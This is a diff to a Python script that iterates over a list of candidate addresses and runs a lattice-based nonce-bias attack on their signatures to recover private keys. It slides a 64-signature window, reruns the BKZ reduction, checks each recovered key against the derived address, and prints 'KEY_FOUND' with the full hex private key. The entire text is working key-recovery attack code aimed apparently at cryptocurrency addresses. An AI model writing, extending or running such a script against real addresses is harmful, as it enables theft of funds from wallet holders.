@@ -7,26 +7,25 @@ spec.loader.exec_module(rec)
 cands = json.load(open("candidates.json"))
 for c in cands:
     addr = c["addr"] if isinstance(c, dict) else c
-    print("=== DIAG", addr, flush=True)
+    print("=== DIAG2", addr, flush=True)
     rows = rec.collect_pairs(addr)
     pairs = [(r[0], r[1]) for r in rows]
-    print("pairs", len(pairs), flush=True)
-    seen = set()
-    for m in (64, 80, 96, len(pairs)):
-        if m > len(pairs) or m in seen:
-            continue
-        seen.add(m)
-        sub = pairs[:m]
+    n = len(pairs)
+    print("pairs", n, flush=True)
+    m = 64
+    hi = 0
+    for start in range(0, max(1, n - m + 1)):
+        sub = pairs[start:start + m]
         sh = sub[:]
         random.Random(113).shuffle(sh)
-        for bkz in (30, 40):
-            res = rec.recover_private_key(sh, bits=6, lsb=True, bkz_block=bkz, bkz_loops=8)
-            if res:
-                key = res[0]
-                der = rec.rawtr_address(key)
-                print("RES m=%d bkz=%d match=%s key=%064x" % (m, bkz, der == addr, key), flush=True)
-                if der == addr:
-                    print("KEY_FOUND", addr, "%064x" % key, flush=True)
-            else:
-                print("res none m=%d bkz=%d" % (m, bkz), flush=True)
-print("DIAG_DONE", flush=True)
+        res = rec.recover_private_key(sh, bits=6, lsb=True, bkz_block=30, bkz_loops=8)
+        if res:
+            key = res[0]
+            der = rec.rawtr_address(key)
+            print("WIN start=%d match=%s key=%064x" % (start, der == addr, key), flush=True)
+            if der == addr:
+                print("KEY_FOUND", addr, "%064x" % key, flush=True)
+                hi = 1
+                break
+    print("done addr", addr, "found", hi, flush=True)
+print("DIAG2_DONE", flush=True)
